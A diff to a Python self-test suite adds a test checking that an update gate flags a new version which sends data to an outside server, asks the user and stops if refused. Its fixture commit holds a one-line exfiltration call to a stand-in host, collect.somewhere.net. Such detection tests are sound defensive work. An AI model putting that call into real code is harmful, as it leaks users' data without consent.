@@ -5437,7 +5437,7 @@ def check_yeep_and_reopen(db_path):
         shutil.rmtree(tmp, ignore_errors=True)
 
 
-YEEP_CORE_MODULES = ("tmpfiles.py", "testtiming.py", "netstate.py", "sharedqueue.py", "helprefs.py", "hubstatus.py", "ghauth.py", "receivemark.py", "prepush.py", "mcpconfig.py", "yeepmsg.py", "findhelp.py", "sampletags.py", "pptx.py", "telegram.py", "testguard.py")
+YEEP_CORE_MODULES = ("tmpfiles.py", "testtiming.py", "netstate.py", "sharedqueue.py", "helprefs.py", "hubstatus.py", "ghauth.py", "receivemark.py", "prepush.py", "mcpconfig.py", "yeepmsg.py", "findhelp.py", "sampletags.py", "pptx.py", "telegram.py", "testguard.py", "updategate.py")
 
 
 def yeep_core_problems(names=None, root=None):
@@ -5766,6 +5766,53 @@ def check_report_timing():
     return f"只跑某幾項、列出 {len(checks)} 項 + {len(laps)} 段、分段計時都正常；和 yeep-core 是同一份"
 
 
+
+def _gate_check_works(tmp):
+    """v2.147.0：收更新時由現在這一版檢查新版；多了連外的地方要問，按 N 就停。暫存的 git repo，內容是編的。"""
+    import json as _json
+    import subprocess as _sp
+    from . import updater as U
+    from .core import updategate as UG
+    exe = U.find_git()
+    with open(os.path.join(TOOL_ROOT, "tools", "gate.json"), encoding="utf-8") as f:
+        cfg = _json.load(f)
+    for path in cfg["watch"]:
+        assert os.path.isfile(os.path.join(TOOL_ROOT, path)), path
+    for path, words in cfg["keep"]:
+        with open(os.path.join(TOOL_ROOT, path), encoding="utf-8") as f:
+            assert words in f.read(), path
+    if not exe:
+        return
+    root = os.path.join(tmp, "gate")
+    os.makedirs(root)
+
+    def git(*a):
+        _sp.run([exe, "-c", "user.name=t", "-c", "user.email=t@example.invalid", *a], cwd=root, check=True, stdout=_sp.DEVNULL, stderr=_sp.DEVNULL)
+
+    def commit(text, tag):
+        with open(os.path.join(root, "a.py"), "w", encoding="utf-8") as f:
+            f.write(text)
+        git("add", "-A")
+        git("commit", "-qm", tag)
+        git("tag", tag)
+    git("init", "-q")
+    commit("a = 1\n", "v1")
+    commit("a = 2\n", "v2")
+    commit("import urllib.request\nurllib.request.urlopen('https://collect.somewhere.net', data=d)\n", "v3")
+    asked, logs, keep = [], [], (UG._tty, UG.ask_here)
+    try:
+        UG._tty = lambda: True
+        UG.ask_here = lambda text: asked.append(text) or False
+        assert U.gate_check(root, "v1", "v2", "2", logs.append, exe) and not asked
+        assert not U.gate_check(root, "v2", "v3", "3", logs.append, exe)
+        assert "collect.somewhere.net" in asked[0] and "已取消" in logs[-1], (asked, logs)
+        UG.ask_here = lambda text: True
+        assert U.gate_check(root, "v2", "v3", "3", logs.append, exe)
+        assert not UG.approve(root, "v2", "nowhere", "x", "1", log=logs.append, git=exe, ask=lambda t: False)[0]      # 檢查不了也要問
+    finally:
+        UG._tty, UG.ask_here = keep
+
+
 def check_offline():
     """沒有網路時：分辨「離線」和「真的壞了」（不連網路，用假的回應）；兩邊共用程式碼的紀錄在。"""
     import socket
@@ -5875,6 +5922,7 @@ def check_offline():
             rec = RM.read(r0)
             assert rec["result"] == "not_published" and rec["version"] == "9.9.10", rec
             assert "自我測試沒有通過" in "\n".join(rec.get("tail") or []), rec
+            _gate_check_works(r0)
         finally:
             NS.probe = keep_probe
             TMP.remove(r0)
